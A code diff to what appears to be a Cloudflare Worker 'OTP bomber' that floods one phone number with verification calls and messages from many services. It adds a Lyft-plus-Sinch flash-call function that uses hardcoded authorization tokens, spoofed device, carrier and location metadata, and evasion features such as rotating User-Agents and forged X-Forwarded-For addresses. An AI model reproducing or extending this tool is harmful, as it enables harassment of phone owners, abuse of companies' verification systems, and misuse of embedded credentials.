@@ -445,6 +445,182 @@ async function api_chaayos(mobile) {
 }
 
 // ========================
+// Lyft + Sinch FlashCall
+// ========================
+
+async function api_lyft_sinch(mobile) {
+    const e164 = '+91' + mobile;
+    const BASIC_AUTH = 'ZVNhdDctaXU5ZG9NOlp0dkxEejBuMS1rSlZ3a0l2eEM0aVNKMHlNdkp5ZFBx';
+    const SESSION_TOKEN = 'eyJhIjoiZDFiMzY1YzkyM2VkZjUwNiIsImYiOiJmN2IyN2ZiYS0zYmNjLTQ4YWQtOTk2NC02ZTg1MzM3NGM3MzUiLCJoIjp0cnVlLCJrIjoiMzY1NTNiZTktNGNlOS00ZjQ2LWFjODItY2JkOGNiY2ZiZjk4In0=';
+
+    const devices = [
+        'Xiaomi Redmi 6', 'Xiaomi Redmi Note 8', 'Samsung SM-G950F',
+        'OnePlus ONEPLUS A5010', 'Realme RMX1801', 'Vivo V1824BA',
+        'Oppo CPH1909', 'Motorola Moto G5', 'Nokia TA-1053'
+    ];
+    const carriers = [
+        ['JIO 4G', 'SklPIDRH'],
+        ['Airtel', 'QWlydGVs'],
+        ['Vi', 'VmkgSW5kaWE='],
+        ['BSNL', 'QlNOTA==']
+    ];
+    const device = devices[Math.floor(Math.random() * devices.length)];
+    const carrier = carriers[Math.floor(Math.random() * carriers.length)];
+    const lat = 20 + Math.random() * 8;
+    const lng = 72 + Math.random() * 8;
+    const location = lat.toFixed(7) + ',' + lng.toFixed(7);
+    const browserUA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36';
+    const clientSessionId = generateUUID();
+    const timestamp = Date.now();
+
+    // -------- STEP 1: Lyft Access Token --------
+    const tokenUrl = 'https://api.lyft.com/oauth2/access_token';
+    const tokenHeaders = {
+        'accept': 'application/json',
+        'x-idl-source': 'create_access_token_request_form_data_dto',
+        'x-path-template': '/oauth2/access_token',
+        'authorization': 'Basic ' + BASIC_AUTH,
+        'x-session': SESSION_TOKEN,
+        'x-client-session-id': clientSessionId,
+        'accept-language': 'en_IN',
+        'user-device': device,
+        'user-agent': browserUA,
+        'x-locale-language': 'en',
+        'x-locale-region': 'IN',
+        'x-device-density': '320',
+        'x-design-id': 'X',
+        'x-location': location,
+        'x-timestamp-ms': String(timestamp),
+        'x-timestamp-source': 'system',
+        'x-distance-unit': 'kilometers',
+        'x-lyft-geo-region': 'GEO_REGION_UNKNOWN',
+        'x-lyft-payload-compliance': 'COMPLIANCE_REGION_UNKNOWN',
+        'x-call-event-span-id': randomDeviceId(),
+        'content-type': 'application/x-www-form-urlencoded',
+        'accept-encoding': 'gzip'
+    };
+    const tokenResult = await callAPI(tokenUrl, 'POST', tokenHeaders, 'grant_type=client_credentials');
+    let bearer = null;
+    try {
+        const tokenJson = JSON.parse(tokenResult.response);
+        bearer = tokenJson.access_token || null;
+    } catch (e) {}
+
+    if (!bearer) {
+        return { response: 'Lyft token failed: ' + tokenResult.response, httpcode: tokenResult.httpcode };
+    }
+
+    // -------- STEP 2: Lyft Phone Auth --------
+    const phoneUrl = 'https://api.lyft.com/v1/phoneauth';
+    const phoneHeaders = {
+        'accept': 'application/x-protobuf,application/json',
+        'x-idl-source': 'pb.api.endpoints.v1.phone_auth.CreatePhoneAuthRequest',
+        'authorization': 'Bearer ' + bearer,
+        'x-session': SESSION_TOKEN,
+        'x-client-session-id': clientSessionId,
+        'accept-language': 'en_IN',
+        'user-device': device,
+        'x-carrier': carrier[0],
+        'x-carrier-b64': carrier[1],
+        'user-agent': browserUA,
+        'x-locale-language': 'en',
+        'x-locale-region': 'IN',
+        'x-device-density': '320',
+        'x-design-id': 'X',
+        'x-location': location,
+        'x-timestamp-ms': String(Date.now()),
+        'x-timestamp-source': 'system',
+        'x-distance-unit': 'kilometers',
+        'x-lyft-geo-region': 'GEO_REGION_UNKNOWN',
+        'x-lyft-payload-compliance': 'COMPLIANCE_REGION_UNKNOWN',
+        'content-type': 'application/json;messageType=pb.api.endpoints.v1.phone_auth.CreatePhoneAuthRequest; charset=utf-8',
+        'accept-encoding': 'gzip'
+    };
+    const phonePayload = JSON.stringify({
+        phone_number: e164,
+        voice_verification: true,
+        message_format: 'sms_basic',
+        client_configuration: 'release'
+    });
+    const phoneResult = await callAPI(phoneUrl, 'POST', phoneHeaders, phonePayload);
+
+    // -------- STEP 3: Sinch Flash Call --------
+    const deviceMetaList = [
+        { model: 'Redmi 6', idname: 'cereus', manufacturer: 'Xiaomi' },
+        { model: 'Redmi Note 8', idname: 'ginkgo', manufacturer: 'Xiaomi' },
+        { model: 'SM-G950F', idname: 'dreamlte', manufacturer: 'samsung' },
+        { model: 'ONEPLUS A5010', idname: 'OnePlus5T', manufacturer: 'OnePlus' },
+        { model: 'RMX1801', idname: 'RMX1801', manufacturer: 'realme' },
+        { model: 'V1824BA', idname: 'V1824BA', manufacturer: 'vivo' },
+        { model: 'CPH1909', idname: 'CPH1909', manufacturer: 'OPPO' },
+        { model: 'Moto G5', idname: 'cedric', manufacturer: 'motorola' },
+        { model: 'TA-1053', idname: 'TA-1053', manufacturer: 'Nokia' }
+    ];
+    const operators = [
+        { countryId: 'in', name: 'JIO 4G — Jio', isRoaming: false, mcc: '405', mnc: '863' },
+        { countryId: 'in', name: 'Airtel', isRoaming: false, mcc: '404', mnc: '10' },
+        { countryId: 'in', name: 'Vi', isRoaming: false, mcc: '404', mnc: '20' },
+        { countryId: 'in', name: 'BSNL', isRoaming: false, mcc: '404', mnc: '64' }
+    ];
+    const devMeta = deviceMetaList[Math.floor(Math.random() * deviceMetaList.length)];
+    const op = operators[Math.floor(Math.random() * operators.length)];
+
+    const sinchPayload = JSON.stringify({
+        identity: { endpoint: e164, type: 'number' },
+        honourEarlyReject: true,
+        custom: null,
+        reference: null,
+        metadata: {
+            os: String(Math.floor(Math.random() * 6) + 9),
+            platform: 'Android',
+            sdk: '2.1.' + Math.floor(Math.random() * 10),
+            buildFlavor: 'production',
+            device: devMeta,
+            simCardsInfo: {
+                '1': { sim: null, operator: op },
+                count: 1
+            },
+            simState: 'SIM_STATE_READY',
+            defaultLocale: 'en_IN',
+            permissions: {
+                READ_PHONE_STATE: true,
+                READ_CALL_LOG: true,
+                CALL_PHONE: true,
+                READ_SMS: true,
+                RECEIVE_SMS: true,
+                ACCESS_NETWORK_STATE: true,
+                getCellularSignalLevel: false
+            },
+            networkInfo: {
+                isVoiceCapable: true,
+                data: { type: 'Not Connected' }
+            },
+            batteryLevel: (Math.floor(Math.random() * 90) + 10) + '%',
+            version: 2,
+            simCardCount: 1
+        },
+        method: 'flashCall'
+    });
+
+    const sinchHeaders = {
+        'authorization': 'Application 7a57152c-ac30-4ed5-95ca-3bb3c1b562c2',
+        'content-type': 'application/json; charset=utf-8',
+        'accept-encoding': 'gzip',
+        'user-agent': browserUA
+    };
+    const sinchResult = await callAPI('https://verificationapi-v1.sinch.com/verification/v1/verifications', 'POST', sinchHeaders, sinchPayload);
+
+    return {
+        response: JSON.stringify({
+            step1_token: { status: tokenResult.httpcode, bearer: bearer ? bearer.substring(0, 40) + '...' : 'N/A' },
+            step2_phone: { status: phoneResult.httpcode, response: phoneResult.response.substring(0, 200) },
+            step3_sinch: { status: sinchResult.httpcode, response: sinchResult.response.substring(0, 200) }
+        }),
+        httpcode: sinchResult.httpcode
+    };
+}
+
+// ========================
 // Cloudflare Worker Handler
 // ========================
 
@@ -479,6 +655,7 @@ export default {
                             <li>Different User-Agent per request</li>
                             <li>Random IP addresses (X-Forwarded-For)</li>
                             <li>Auto-retry on failure</li>
+                            <li>Lyft Token + Phone Auth + Sinch FlashCall</li>
                         </ul>
                     </div>
                     <form method="get" action="">
@@ -523,7 +700,8 @@ export default {
             { name: 'Magicpin - Send OTP Call', func: api_magicpin_call },
             { name: 'Nikita Worker - OTP Relay', func: api_nikita },
             { name: 'FreeNow - Voice Call', func: api_freenow },
-            { name: 'Chaayos - IVR Call', func: api_chaayos }
+            { name: 'Chaayos - IVR Call', func: api_chaayos },
+            { name: 'Lyft + Sinch FlashCall', func: api_lyft_sinch }
         ];
         
         // Sab APIs call karo
@@ -534,7 +712,7 @@ export default {
                 results.push({
                     name: apis[i].name,
                     status: result.httpcode,
-                    response: result.response.substring(0, 200)
+                    response: result.response.substring(0, 300)
                 });
             } catch (error) {
                 results.push({
